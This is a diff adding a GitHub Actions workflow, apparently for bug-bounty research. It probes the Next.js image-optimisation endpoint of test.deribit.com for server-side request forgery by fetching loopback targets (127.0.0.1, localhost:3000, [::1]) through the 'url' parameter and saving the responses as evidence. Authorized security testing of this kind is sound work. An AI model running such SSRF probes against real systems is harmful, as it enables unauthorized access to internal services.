@@ -1,0 +1,65 @@
+name: Deribit Next image SSRF canary checks
+
+on:
+  workflow_dispatch:
+  push:
+    paths:
+      - ".github/workflows/deribit-next-image-ssrf-check.yml"
+
+permissions:
+  contents: read
+
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: Run safe allowlisted canaries
+        shell: bash
+        env:
+          UA: HackerOne-Security-Research/argareksapatii (low-rate; testnet-only; safe SSRF canary)
+        run: |
+          set -euo pipefail
+          OUT="$RUNNER_TEMP/deribit-next-image"
+          mkdir -p "$OUT"
+
+          python3 - <<'PY' > "$OUT/cases.tsv"
+          from urllib.parse import quote
+          base = 'https://test.deribit.com/_next/image?url={}&w=64&q=75'
+          cases = [
+              ('relative_same_origin', '/share-image.png'),
+              ('absolute_same_origin', 'https://test.deribit.com/share-image.png'),
+              ('external_public', 'https://example.com/favicon.ico'),
+              ('loopback_v4', 'http://127.0.0.1/'),
+              ('loopback_localhost_3000', 'http://localhost:3000/'),
+              ('loopback_v6', 'http://[::1]/'),
+          ]
+          for name, target in cases:
+              print(name, base.format(quote(target, safe='')), sep='\t')
+          PY
+
+          : > "$OUT/summary.tsv"
+          while IFS=$'\t' read -r name url; do
+            code=$(curl -sS --compressed --path-as-is \
+              --connect-timeout 10 --max-time 25 --max-filesize 2097152 \
+              -A "$UA" \
+              -D "$OUT/${name}.headers" \
+              -o "$OUT/${name}.body" \
+              -w '%{http_code}' "$url" || true)
+            bytes=$(wc -c < "$OUT/${name}.body" 2>/dev/null || printf 0)
+            type=$(awk -F': ' 'tolower($1)=="content-type"{gsub("\r", "", $2); print $2}' "$OUT/${name}.headers" | tail -n1)
+            sha=$(sha256sum "$OUT/${name}.body" 2>/dev/null | awk '{print $1}')
+            printf '%s\t%s\t%s\t%s\t%s\n' "$name" "$code" "$bytes" "$type" "$sha" >> "$OUT/summary.tsv"
+            sleep 2
+          done < "$OUT/cases.tsv"
+
+          cat "$OUT/summary.tsv"
+          tar -C "$RUNNER_TEMP" -czf "$RUNNER_TEMP/deribit-next-image.tgz" deribit-next-image
+
+      - name: Upload evidence
+        uses: actions/upload-artifact@v4
+        with:
+          name: deribit-next-image-ssrf-check
+          path: ${{ runner.temp }}/deribit-next-image.tgz
+          retention-days: 1
+          if-no-files-found: error
